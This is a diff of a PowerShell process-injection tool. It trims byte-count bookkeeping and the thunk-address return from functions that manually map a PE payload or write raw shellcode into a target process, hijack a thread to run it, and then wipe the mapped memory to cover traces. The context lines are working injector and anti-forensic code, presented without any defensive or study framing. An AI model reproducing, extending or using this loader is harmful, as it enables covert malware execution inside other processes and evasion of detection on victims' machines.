@@ -481,7 +481,6 @@ function PutStub {
 
 function Wipe {
     param($nt, [IntPtr]$procHandle, $ranges, $sectProt, [Int64]$remoteBase, [int]$imageLength)
-    $bytes = 0
     $skipped = 0
     $dirty = 0
     $checked = 0
@@ -497,7 +496,6 @@ function Wipe {
             Prot $nt $procHandle ([IntPtr]$pageStart) ($pageEnd - $pageStart) 0x04
             WMem $nt $procHandle ([IntPtr]($remoteBase + $rva)) (New-Object byte[] $len)
             Prot $nt $procHandle ([IntPtr]$pageStart) ($pageEnd - $pageStart) $prot
-            $bytes += $len
             $back = RMem $nt $procHandle ([IntPtr]($remoteBase + $rva)) $len
             if ($null -ne $back) {
                 $checked++
@@ -507,7 +505,7 @@ function Wipe {
             $skipped++
         }
     }
-    return @($bytes, $skipped, $dirty, $checked)
+    return @($skipped, $dirty, $checked)
 }
 
 function Call {
@@ -654,7 +652,6 @@ function Run {
         throw "$Label : NtResumeThread failed 0x$(($sts -band 0xFFFFFFFF).ToString('X'))"
     }
     $null = $nt::NtClose($hThread)
-    return $thunkAddr
 }
 
 function Map {
@@ -926,7 +923,7 @@ function Map {
     }
 
     $entryAddr = [IntPtr]($remoteBase + $entryRVA)
-    $thunkAddr = Run -nt $nt -procHandle $procHandle -entry $entryAddr -tlsIndex $tlsIndex -tlsBlock $tlsBlock -Label "entry"
+    Run -nt $nt -procHandle $procHandle -entry $entryAddr -tlsIndex $tlsIndex -tlsBlock $tlsBlock -Label "entry"
     Log "Thread was hijacked" "Success"
 
     Start-Sleep -Seconds 8
@@ -940,8 +937,8 @@ function Map {
     $allNames.AddRange($scrubDelay)
     if ($allNames.Count -gt 0 -and (Alive $nt $procHandle)) {
         $wr = Wipe $nt $procHandle $allNames $sectProt $remoteBase $img.Length
-        $skipped = $wr[1]
-        Log ("Scrubbed {0}/{1}{2}" -f ($wr[3] - $wr[2]), $wr[3],
+        $skipped = $wr[0]
+        Log ("Scrubbed {0}/{1}{2}" -f ($wr[2] - $wr[1]), $wr[2],
             $(if ($skipped -gt 0) { " ($skipped skipped)" } else { '' })) "Step"
     }
 
@@ -1003,8 +1000,6 @@ if (-not (Alive $nativeType $h)) {
 }
 Log "$targetName found" "Success"
 
-$thunkAddr = [IntPtr]::Zero
-
 try {
     if ($payloadBytes[0] -eq 0x4D -and $payloadBytes[1] -eq 0x5A) {
         Log "Payload is a native PE - mapping manually..." "Info"
@@ -1018,7 +1013,7 @@ try {
         if ($sts -ne 0) { throw "allocation failed" }
         WMem $nativeType $h $addr $payloadBytes
         $null = $nativeType::FlushInstructionCache($h, $addr, [UIntPtr]::new($payloadBytes.Length))
-        $thunkAddr = Run -nt $nativeType -procHandle $h -entry $addr -Label "shellcode"
+        Run -nt $nativeType -procHandle $h -entry $addr -Label "shellcode"
         Log "Thread was hijacked" "Success"
     }
 } catch {
